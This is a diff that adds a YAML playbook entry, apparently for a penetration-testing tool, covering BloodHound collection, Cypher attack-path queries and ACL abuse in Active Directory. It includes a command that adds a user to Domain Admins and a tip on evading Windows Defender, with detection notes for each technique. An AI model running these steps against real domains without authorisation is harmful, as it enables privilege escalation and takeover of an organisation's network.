@@ -1,0 +1,95 @@
+id: bloodhound
+title: BloodHound Analysis & Attack Path Discovery
+category: ad
+description: Collect Active Directory relationship data using SharpHound or bloodhound-python, execute high-value Cypher queries to find shortest paths to Domain Admin, and abuse ACL relationships.
+triggers:
+  ports:
+    - 88
+    - 389
+    - 445
+    - 636
+tags:
+  - bloodhound
+  - sharphound
+  - cypher
+  - acl-abuse
+  - attack-paths
+  - active-directory
+techniques:
+  - id: bloodhound-python-ingest
+    title: Domain Ingestion via bloodhound-python (Remote / Linux)
+    phase: enumeration
+    purpose: Collect all AD users, groups, computers, sessions, trusts, and ACLs remotely from Linux using valid domain credentials.
+    commands:
+      - cmd: bloodhound-python -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN|corp.local}}' -dc '{{TARGET}}' -c All --zip -ns {{TARGET}}
+    expectedOutput:
+      - '[+] Connecting to LDAP server...'
+      - '[+] Dumping domain users, groups, computers, trusts...'
+      - '[+] Compressing output into bloodhound_TIMESTAMP.zip'
+    commonMistakes:
+      - Ensure DNS resolution for domain FQDN or specify `-ns <DC_IP>` and `-dc <DC_IP>`.
+    why: One set of domain creds can read the directory’s users, groups, ACLs, sessions, and trusts over LDAP/SMB; collecting it all builds the graph that reveals non-obvious privilege paths.
+    detection: Bulk LDAP queries and SMB session enumeration (NetSessionEnum) across many hosts from one source in a short window.
+    references:
+      - https://github.com/SpecterOps/BloodHound
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - bloodhound
+      - enumeration
+  - id: bloodhound-sharphound-ingest
+    title: SharpHound Ingestor Execution (Windows Shell)
+    phase: enumeration
+    purpose: Execute SharpHound on a compromised Windows domain joined host to collect session data, local admin memberships, and object relationships.
+    commands:
+      - cmd: .\\SharpHound.exe -c All --outputdirectory C:\\Windows\\Temp --zipfilename bh_data.zip
+    expectedOutput:
+      - '[*] Initializing SharpHound...'
+      - '[*] Resolving Domain Controllers...'
+      - '[*] SharpHound Enumeration Completed. Zip file written to C:\Windows\Temp\bh_data.zip'
+    commonMistakes:
+      - Windows Defender may block SharpHound. Use memory injection, PowerShell reflection, or obfuscated builds.
+    why: Run from a domain host, SharpHound gathers session and local-group data that remote collection misses, completing the attack graph with who-is-logged-on-where.
+    detection: SharpHound’s signature burst of LDAP + SAMR + NetSessionEnum/NetLocalGroup calls fanned across the domain; EDR flags the collector itself.
+    references:
+      - https://bloodhound.readthedocs.io/
+    tags:
+      - ad
+      - bloodhound
+      - enumeration
+  - id: bloodhound-high-value-cypher
+    title: Query Shortest Paths to Domain Admins & Unconstrained Delegation
+    phase: enumeration
+    purpose: Execute Cypher queries within BloodHound to identify privilege paths, DCSync rights, and unconstrained delegation hosts.
+    commands:
+      - cmd: MATCH (m:User {name:'{{USERNAME|USER}}@{{DOMAIN|CORP.LOCAL}}'}),(n:Group {name:'DOMAIN ADMINS@{{DOMAIN|CORP.LOCAL}}'}), p=shortestPath((m)-[r:MemberOf|HasSession|AdminTo|AllExtendedRights|GenericAll|GenericWrite|WriteDacl|WriteOwner*1..]->(n)) RETURN p
+    expectedOutput:
+      - Shortest graph path displayed linking compromised user to Domain Admins group via intermediate hops.
+    commonMistakes:
+      - BloodHound node names are uppercase (e.g. `USER@DOMAIN.LOCAL`).
+    why: BloodHound models AD as a graph, so Cypher shortest-path queries turn a mesh of rights into a concrete chain from your foothold to Domain Admin, DCSync, or unconstrained delegation.
+    detection: Purely offline analysis of already-collected data — no target-side footprint.
+    references:
+      - https://bloodhound.readthedocs.io/en/latest/data-analysis/cypher-query-language.html
+    tags:
+      - ad
+      - bloodhound
+      - analysis
+  - id: bloodhound-genericall-abuse
+    title: Abuse GenericAll / GenericWrite on Target User or Group
+    phase: exploitation
+    purpose: Leverage full control (GenericAll) or WriteDacl permissions on an AD object to reset password, grant rights, or add user to Domain Admins.
+    commands:
+      - cmd: netexec smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN|corp.local}}' -M dacl -o ACTION=add-member TARGET_GROUP='Domain Admins' USER='{{USERNAME}}'
+    expectedOutput:
+      - '[+] Successfully added user to group: Domain Admins'
+    commonMistakes:
+      - Ensure you have write permission on the target group object or WriteDacl.
+    why: 'GenericAll/WriteDacl over an object is effectively ownership: you can reset its password, add it to a group, or write shadow credentials — converting an ACL edge into account takeover.'
+    detection: Password resets (4724), group membership changes (4728/4732/4756), or DACL writes (4662/5136) by an account that has no business making them.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - acl-abuse
+      - privesc
